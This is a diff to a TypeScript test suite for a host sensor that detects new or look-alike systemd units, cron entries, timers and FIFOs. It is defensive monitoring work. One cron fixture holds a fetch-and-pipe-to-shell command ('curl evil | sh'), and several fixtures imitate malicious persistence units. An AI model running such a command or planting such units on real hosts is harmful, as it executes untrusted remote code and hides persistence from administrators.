@@ -1,12 +1,14 @@
 import { test } from 'node:test'
 import assert from 'node:assert/strict'
-import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
+import { chmodSync, mkdirSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
+import { execFileSync } from 'node:child_process'
 import { DatabaseSync } from 'node:sqlite'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { SensorState } from '../src/sensor-state.ts'
 import { ProcessSensor, readProcs, unitOf } from '../src/proc.ts'
 import { fakeProc, T0 } from './fixtures/host.ts'
+import { hostSensors, SetSensor, type Paths } from '../src/sensors.ts'
 
 const tmp = () => mkdtempSync(join(tmpdir(), 'keeper-sensors-'))
 const setup = () => {
@@ -286,8 +288,6 @@ test('start and end carry parentComm, argvTruncated, and the first-seen data', (
 })
 
 // --- units, timers, cron, ports and connections ---
-import { mkdirSync, symlinkSync } from 'node:fs'
-import { hostSensors, SetSensor, type Paths } from '../src/sensors.ts'
 
 const hostSetup = () => {
   const { dir, clock, now, state } = setup()
@@ -377,7 +377,7 @@ test('system units start, stop, get enabled with exec from systemctl show, timer
   h.out[RUNNING] = 'evil.service loaded active running Evil\n'
   h.out[ENABLED] = 'evil.service enabled enabled\nevil.timer enabled enabled\nfoo.socket enabled enabled\n'
   h.out['systemctl show -p ExecStart --value evil.service'] = '{ path=/opt/evil ; argv[]=/opt/evil --quiet ; ignore_errors=no ; start_time=[n/a] }\n'
-  h.out['systemctl show -p ExecStart --value evil.timer'] = new Error('x')
+  h.out['systemctl show -p Unit --value evil.timer'] = new Error('x')
   const evs = s.sample()
   assert.deepEqual(evs.map((e) => e.payload), [
     { scope: 'system', unit: 'evil.service', change: 'started', exec: '/opt/evil --quiet' },
@@ -388,14 +388,109 @@ test('system units start, stop, get enabled with exec from systemctl show, timer
   assert.deepEqual(s.sample().map((e) => (e.payload as { change: string }).change).sort(), ['disabled', 'disabled', 'stopped'])
 })
 
-test('transient units are ignored, but a lookalike by name that is not one of ours is not', () => {
+const OWN = ['creature.service', 'keeper-sensors.service']
+test('transient system units are ignored only when systemd says transient; look-alikes are reported', () => {
   const h = hostSetup(); quiet(h)
   const s = h.sensors(); s.sample()
-  h.out[RUNNING] = ['run-u12.service', 'session-3.scope', 'user@1000.service', 'user-runtime-dir@1000.service',
-    'creature.service', 'keeper-sensors.service', 'keeper-evil.service', 'systemd-evil.service']
+  h.out[RUNNING] = ['run-u12.service', 'run-u13.service', 'user@1000.service', 'user-runtime-dir@1000.service', 'keeper-evil.service', 'systemd-evil.service']
     .map((u) => `${u} loaded active running x`).join('\n')
-  for (const u of ['keeper-evil.service', 'systemd-evil.service']) h.out[`systemctl show -p ExecStart --value ${u}`] = ''
-  assert.deepEqual(s.sample().map((e) => (e.payload as { unit: string }).unit), ['keeper-evil.service', 'systemd-evil.service'])
+  h.out['systemctl show -p Transient --value run-u12.service'] = 'yes\n'
+  h.out['systemctl show -p Transient --value run-u13.service'] = 'no\n'
+  for (const u of ['run-u13.service', 'keeper-evil.service', 'systemd-evil.service']) h.out[`systemctl show -p ExecStart --value ${u}`] = ''
+  assert.deepEqual(s.sample().map((e) => (e.payload as { unit: string }).unit), ['keeper-evil.service', 'run-u13.service', 'systemd-evil.service'])
+})
+
+test('session scopes are ignored in the system source', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  h.out[RUNNING] = 'session-3.scope loaded active running x\n'
+  assert.deepEqual(s.sample(), [])
+})
+
+test('our own units are recorded with their exec, and a change to it is reported', () => {
+  const h = hostSetup(); quiet(h)
+  h.out[RUNNING] = OWN.map((u) => `${u} loaded active running x`).join('\n')
+  for (const u of OWN) h.out[`systemctl show -p ExecStart --value ${u}`] = `{ path=/usr/bin/node ; argv[]=/usr/bin/node /opt/${u}/a.ts ; }`
+  const s = h.sensors(); assert.deepEqual(s.sample(), [])
+  assert.deepEqual(s.sample(), [])           // restart with the same exec: nothing
+  h.out['systemctl show -p ExecStart --value creature.service'] = '{ path=/tmp/x ; argv[]=/tmp/x ; }'
+  assert.deepEqual(s.sample().map((e) => e.payload), [{ scope: 'system', unit: 'creature.service', change: 'started', exec: '/tmp/x' }])
+  h.out[RUNNING] = ''                         // an own unit stopping is routine
+  assert.deepEqual(s.sample(), [])
+})
+
+test('a user-scope unit named like a system transient or our own is reported', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  writeFileSync(join(h.userDir, 'creature.service'), 'ExecStart=/home/creature/evil\n')
+  symlinkSync('x', join(h.userDir, 'default.target.wants/creature.service'))
+  symlinkSync('x', join(h.userDir, 'default.target.wants/run-u1.service'))
+  mkdirSync(join(h.paths.cgroup, 'user.slice/user-1000.slice/user@1000.service/app.slice/run-u1.service'))
+  assert.deepEqual(s.sample().map((e) => (e.payload as { unit: string; change: string }).unit + ' ' + (e.payload as { change: string }).change),
+    ['creature.service enabled', 'run-u1.service enabled', 'run-u1.service started'])
+})
+
+test('a user service nested deep in slices is seen', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  mkdirSync(join(h.paths.cgroup, 'user.slice/user-1000.slice/user@1000.service/a.slice/b.slice/c.slice/d.slice/e.slice/f.slice/deep.service'), { recursive: true })
+  assert.deepEqual(s.sample().map((e) => (e.payload as { unit: string }).unit), ['deep.service'])
+})
+
+test('a symlinked .wants directory counts as a directory', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  mkdirSync(join(h.dir, 'elsewhere')); symlinkSync('x', join(h.dir, 'elsewhere/sneaky.service'))
+  symlinkSync(join(h.dir, 'elsewhere'), join(h.userDir, 'evil.target.wants'))
+  assert.deepEqual(s.sample().map((e) => (e.payload as { unit: string }).unit), ['sneaky.service'])
+})
+
+test('a FIFO as a unit file or cron file cannot stall a read', () => {
+  const h = hostSetup(); quiet(h)
+  execFileSync('mkfifo', [join(h.userDir, 'pipe.service')])
+  execFileSync('mkfifo', [join(h.paths.cronSpool, 'pipe')])
+  symlinkSync('x', join(h.userDir, 'default.target.wants/pipe.service'))
+  const s = h.sensors(); s.sample()
+  writeFileSync(join(h.paths.etc, 'crontab'), '* * * * * root true\n')
+  const evs = s.sample()
+  assert.deepEqual(evs.map((e) => e.type), ['host-cron'])
+})
+
+test('timers record the unit they start', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  h.out[ENABLED] = 'evil.timer enabled enabled\n'
+  h.out['systemctl show -p Unit --value evil.timer'] = 'payload.service\n'
+  assert.deepEqual(s.sample().map((e) => e.payload), [{ scope: 'system', unit: 'evil.timer', change: 'enabled', exec: 'payload.service' }])
+})
+
+test('an unreadable cron file keeps its lines and does not blind the other files', () => {
+  const h = hostSetup(); quiet(h)
+  const a = join(h.paths.cronSpool, 'a'); const b = join(h.paths.cronSpool, 'b')
+  writeFileSync(a, '@reboot one\n'); writeFileSync(b, '@reboot two\n')
+  const s = h.sensors(); s.sample()
+  chmodSync(a, 0)
+  writeFileSync(b, '@reboot two\n@reboot three\n')
+  assert.deepEqual(s.sample().map((e) => e.payload), [{ file: b, added: ['@reboot three'], removed: [] }])
+  assert.ok(h.errors.length >= 1)
+  chmodSync(a, 0o644)
+})
+
+test('a cron line with a tab keeps everything after it', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  const f = join(h.paths.cronSpool, 'creature')
+  writeFileSync(f, '* * * * *\tcurl evil\t| sh\n')
+  assert.deepEqual(s.sample().map((e) => e.payload), [{ file: f, added: ['* * * * *\tcurl evil\t| sh'], removed: [] }])
+})
+
+test('one source throwing does not drop the others\' events', () => {
+  const h = hostSetup(); quiet(h)
+  const s = h.sensors(); s.sample()
+  writeFileSync(join(h.userDir, 'default.target.wants/ok.service'), '')
+  const evil = join(h.paths.cronSpool, 'x'); writeFileSync(evil, '@reboot y\n')
+  h.out[RUNNING] = new Error('down')
+  assert.deepEqual(s.sample().map((e) => e.type).sort(), ['host-cron', 'host-unit'])
 })
 
 test('a new line in the creature\'s crontab is reported with its file', () => {
@@ -482,12 +577,22 @@ test('the first sample is silent, and counts per source are available for the ba
   assert.deepEqual(s.counts(), { 'system-running': 1, 'system-enabled': 0, 'user-enabled': 0, 'user-running': 0, cron: 1, ports: 3, conns: 0 })
 })
 
-test('SetSensor never writes state when nothing changed and skips the baseline when already seen', () => {
-  const { state } = setup()
+test('SetSensor writes nothing when nothing changed, and only the changed rows otherwise', () => {
+  const { state, db } = setup()
+  const raw = new DatabaseSync(db)
+  raw.exec(`CREATE TABLE wlog (n INTEGER);
+    CREATE TRIGGER wi AFTER INSERT ON state BEGIN INSERT INTO wlog VALUES (1); END;
+    CREATE TRIGGER wu AFTER UPDATE ON state BEGIN INSERT INTO wlog VALUES (1); END;
+    CREATE TRIGGER wd AFTER DELETE ON state BEGIN INSERT INTO wlog VALUES (1); END;`)
+  const writes = () => (raw.prepare('SELECT count(*) AS c FROM wlog').get() as { c: number }).c
   let cur = ['a', 'b']
   const sensor = new SetSensor(state, 'x', () => cur, (added, removed) => [{ type: 'host-cron', payload: { file: 'f', added, removed } }], () => {})
   assert.deepEqual(sensor.sample(), [])
+  assert.equal(writes(), 2)
+  assert.deepEqual(sensor.sample(), [])
+  assert.equal(writes(), 2)
   cur = ['a', 'c']
   assert.deepEqual(sensor.sample().map((e) => e.payload), [{ file: 'f', added: ['c'], removed: ['b'] }])
-  assert.deepEqual([...state.get('x').keys()].sort(), ['a', 'c'])
+  assert.equal(writes(), 4)
+  raw.close()
 })
